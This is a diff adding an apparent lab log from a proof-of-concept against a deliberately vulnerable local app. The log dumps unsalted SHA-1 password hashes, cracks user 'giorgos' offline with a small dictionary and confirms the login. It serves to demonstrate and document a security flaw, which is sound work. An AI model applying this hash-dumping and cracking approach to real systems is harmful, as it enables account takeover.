@@ -1,0 +1,14 @@
+# captured 2026-12-02T15:36:20Z against vulnerable edition (local, fictional data)
+
+== PoC Insecure Password Storage (unsalted SHA-1) ==
+[1] Dumping users.password_hash from the local lab DB ...
+    admin	6b018bfa7a54ddd1bf8f6a1bdaeb107056506873
+    giorgos	6b018bfa7a54ddd1bf8f6a1bdaeb107056506873
+    maria	6b018bfa7a54ddd1bf8f6a1bdaeb107056506873
+    andreas	6b018bfa7a54ddd1bf8f6a1bdaeb107056506873
+[2] Target 'giorgos' stored hash: 6b018bfa7a54ddd1bf8f6a1bdaeb107056506873
+[3] Trying 6 candidate passwords offline ...
+    CRACKED: 'giorgos' password = 'Student123!'  (SHA1 matches stored digest)
+[4] Confirming the cracked password logs in ...
+    login flow HTTP 200 (302/200 = accepted)
+RESULT: VULNERABLE — unsalted SHA-1 let a tiny offline dictionary recover the password.
